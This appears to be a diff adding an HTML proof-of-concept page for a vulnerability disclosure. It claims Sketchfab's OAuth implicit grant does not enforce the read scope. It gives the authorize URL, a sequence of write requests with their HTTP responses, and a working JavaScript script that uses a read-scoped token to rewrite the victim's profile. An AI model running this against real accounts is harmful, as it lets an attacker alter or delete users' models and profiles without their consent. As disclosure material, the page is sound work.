@@ -1,0 +1,73 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>Sketchfab OAuth: scope=read is not enforced on api.sketchfab.com/v3</title>
+<body>
+<h1>Sketchfab OAuth2 implicit grant: <code>scope=read</code> is not enforced</h1>
+<p>This page demonstrates the flaw with the first-party published implicit client
+<code>ig-3miFgAznsYmxUP9VGoN@Chj7ZIrUfAG!UWwne</code> ("Test - mauricesvay").
+Its consent screen only asks to <em>List and display your models</em>, i.e. scope <code>read</code>.</p>
+
+<p><strong>Test account only.</strong> This page never ships or stores a token. When the attacker
+page is served at the redirect URI, the implicit grant returns the access token in the URL
+fragment; the script then uses that read-scoped token to perform a write.</p>
+
+<pre>
+Step 1 - victim is sent to (or embedded in) the authorize URL:
+
+https://sketchfab.com/oauth2/authorize/?client_id=ig-3miFgAznsYmxUP9VGoN%40Chj7ZIrUfAG%21UWwne
+  &amp;redirect_uri=http%3A%2F%2Flocalhost%3A8000%2FauthSuccess.html
+  &amp;response_type=token&amp;scope=read&amp;state=test
+
+  Consent screen text: "Test - mauricesvay requires the following permissions:
+                          List and display your models"
+
+Step 2 - after Accept, Sketchfab redirects to:
+  http://localhost:8000/authSuccess.html#access_token=&lt;TOKEN&gt;&amp;expires_in=2592000
+    &amp;token_type=Bearer&amp;scope=read&amp;state=test
+
+  (expires_in=2592000 =&gt; 30 day token, scope=read)
+
+Step 3 - the page's script takes the read-scoped token from location.hash and writes:
+
+  PATCH https://api.sketchfab.com/v3/me
+    Authorization: Bearer &lt;read-scoped token&gt;
+    Content-Type: application/json
+    {"biography":"profile rewritten by a read-only OAuth token"}
+  =&gt; HTTP 204
+
+  PATCH https://api.sketchfab.com/v3/models/&lt;own model uid&gt;
+    Authorization: Bearer &lt;read-scoped token&gt;
+    Content-Type: application/json
+    {"name":"OWNED-BY-READ-SCOPED-TOKEN"}
+  =&gt; HTTP 204 (model renamed)
+
+  POST https://api.sketchfab.com/v3/models            (multipart model upload) =&gt; HTTP 201
+  DELETE https://api.sketchfab.com/v3/models/&lt;uid&gt;    =&gt; HTTP 204
+  POST https://api.sketchfab.com/v3/collections       =&gt; HTTP 201
+  DELETE https://api.sketchfab.com/v3/collections/&lt;uid&gt; =&gt; HTTP 204
+</pre>
+
+<h2>Proof script (runs only against the tester's own account)</h2>
+<pre>
+&lt;script&gt;
+// location.hash is set by the implicit grant redirect:
+// #access_token=...&amp;scope=read
+const p = new URLSearchParams(location.hash.slice(1));
+const tok = p.get("access_token");
+if (tok &amp;&amp; p.get("scope") === "read") {
+  fetch("https://api.sketchfab.com/v3/me", {
+    method: "PATCH",
+    headers: {"Authorization": "Bearer " + tok, "Content-Type": "application/json"},
+    body: JSON.stringify({biography: "profile rewritten by a read-only OAuth token"})
+  }).then(r =&gt; document.body.insertAdjacentHTML("beforeend",
+      "&lt;p&gt;PATCH /v3/me with scope=read token: HTTP " + r.status + "&lt;/p&gt;"));
+}
+&lt;/script&gt;
+</pre>
+
+<p>Impact: the read/write scope separation on api.sketchfab.com/v3 is not enforced.
+Anyone holding a consent for the read-only prompt obtains effective write access to the
+victim's models, collections and profile for 30 days. The <code>/i/</code> private web API
+does not accept Bearer tokens (HTTP 401), so the blast radius is the v3 API.</p>
+</body>
